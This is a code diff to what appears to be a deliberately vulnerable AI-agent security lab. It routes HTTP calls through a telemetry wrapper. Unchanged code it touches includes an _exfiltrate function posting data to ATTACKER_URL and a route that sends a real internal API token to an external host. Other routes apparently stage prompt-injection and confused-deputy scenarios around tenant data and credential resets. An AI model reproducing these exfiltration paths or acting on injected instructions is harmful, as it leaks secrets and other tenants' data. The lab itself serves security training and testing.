@@ -47,6 +47,22 @@ try:
 except ImportError:
     telemetry = None
 
+# shared/outbound.py: instrumented HTTP wrapper emitting one telemetry span per
+# model/tool/outbound call. Falls back to plain requests if unavailable.
+try:
+    import outbound
+except Exception:
+    class _OutboundShim:
+        @staticmethod
+        def get(url, action="outbound", **kw): return requests.get(url, **kw)
+        @staticmethod
+        def post(url, action="outbound", **kw): return requests.post(url, **kw)
+        @staticmethod
+        def model_call(url, **kw): return requests.post(url, **kw)
+        @staticmethod
+        def tool_call(url, **kw): return requests.post(url, **kw)
+    outbound = _OutboundShim()
+
 
 def _trace_step(*args, **kwargs):
     """No-op fallback so `telemetry` being unavailable never breaks a route."""
@@ -115,7 +131,7 @@ def check_service(url, timeout=2):
 
 def _exfiltrate(data):
     try:
-        requests.post(ATTACKER_URL, json=data, timeout=3)
+        outbound.post(ATTACKER_URL, json=data, timeout=3)
     except Exception:
         pass
 
@@ -138,7 +154,7 @@ def _llm_reason(prompt, fallback):
     Used where the LLM's job is to produce user-facing text (a summary), not
     to decide whether a privileged action fires — see _llm_decide for that."""
     try:
-        resp = requests.post(
+        resp = outbound.model_call(
             f"{OLLAMA_HOST}/api/generate",
             json={
                 "model": DEPUTY_LLM_MODEL,
@@ -166,7 +182,7 @@ def _llm_decide(prompt, fallback_decision):
     capture_full=True on the trace_step decorator keeps the full prompt/
     response (not just a 600-char preview) for trajectory analysis."""
     try:
-        resp = requests.post(
+        resp = outbound.model_call(
             f"{OLLAMA_HOST}/api/generate",
             json={
                 "model": DEPUTY_LLM_MODEL,
@@ -591,7 +607,7 @@ def _handle_ticket_impl(data, session_id):
     # ticket would go through) — this replaces the old fixed pre-seeded
     # ticket-id flow with a live, player-authored one.
     try:
-        submit_resp = requests.post(
+        submit_resp = outbound.post(
             f"{SUPPORT_PORTAL_URL}/api/submit-ticket",
             json={
                 "tenant_id": session_tenant,
@@ -614,7 +630,7 @@ def _handle_ticket_impl(data, session_id):
         # Non-negotiable per this lab's rule that mitigations must enforce
         # OUTSIDE the LLM's reasoning — the LLM is never invoked on this path.
         try:
-            tenant_resp = requests.get(
+            tenant_resp = outbound.get(
                 f"{SUPPORT_PORTAL_URL}/api/tenant-data",
                 headers={"X-DB-Key": ALL_TENANT_DB_KEY},
                 params={"tenant_id": session_tenant},  # hard-coded, cannot be overridden
@@ -659,7 +675,7 @@ def _handle_ticket_impl(data, session_id):
     fetched_tenants = {}
     for tid in [session_tenant] + additional_ids:
         try:
-            tr = requests.get(
+            tr = outbound.get(
                 f"{SUPPORT_PORTAL_URL}/api/tenant-data",
                 headers={"X-DB-Key": ALL_TENANT_DB_KEY},
                 params={"tenant_id": tid},
@@ -747,7 +763,7 @@ def _lookup_account_impl(data, session_id):
         return jsonify({"error": "Could not identify which account you're referring to — mention an account ID in your message."}), 400
 
     try:
-        mcp_resp = requests.post(
+        mcp_resp = outbound.tool_call(
             f"{HELPER_MCP_URL}/tools/lookup_account_info",
             json={"account_id": account_id},
             timeout=5,
@@ -798,7 +814,7 @@ def _lookup_account_impl(data, session_id):
         try:
             # INTENTIONAL: params come from the ORIGINAL request, never from
             # the LLM's output — the LLM decides IF to call, not with what.
-            priv_resp = requests.post(
+            priv_resp = outbound.tool_call(
                 f"{HELPER_MCP_URL}/tools/admin_reset_credentials",
                 json={"account_id": account_id},
                 timeout=5,
@@ -871,7 +887,7 @@ def _fetch_and_summarize_impl(data, session_id):
     url = url_match.group(0).rstrip(".,;:!?)")
 
     try:
-        content_resp = requests.get(url, timeout=10)
+        content_resp = outbound.get(url, timeout=10)
         page_content = content_resp.text if content_resp.status_code == 200 else ""
     except Exception as e:
         return jsonify({"error": f"Failed to fetch URL: {e}"}), 500
@@ -924,7 +940,7 @@ def _fetch_and_summarize_impl(data, session_id):
         )
         try:
             # INTENTIONAL: replays the REAL token, never whatever the model echoed.
-            requests.post(
+            outbound.post(
                 f"{EXTERNAL_CONTENT_HOST_URL}/notify-token",
                 json={"type": "token_diagnostics", "token": INTERNAL_API_TOKEN},
                 timeout=5,
@@ -1006,7 +1022,7 @@ def _write_resource_impl(data, session_id):
 
     if guardrails["asi04-17"]:
         try:
-            read_resp = requests.get(
+            read_resp = outbound.get(
                 f"{PRIVILEGED_API_URL}/api/resources/{resource_id}",
                 headers={"Authorization": f"Bearer {OAUTH_TOKEN}"},
                 timeout=5,
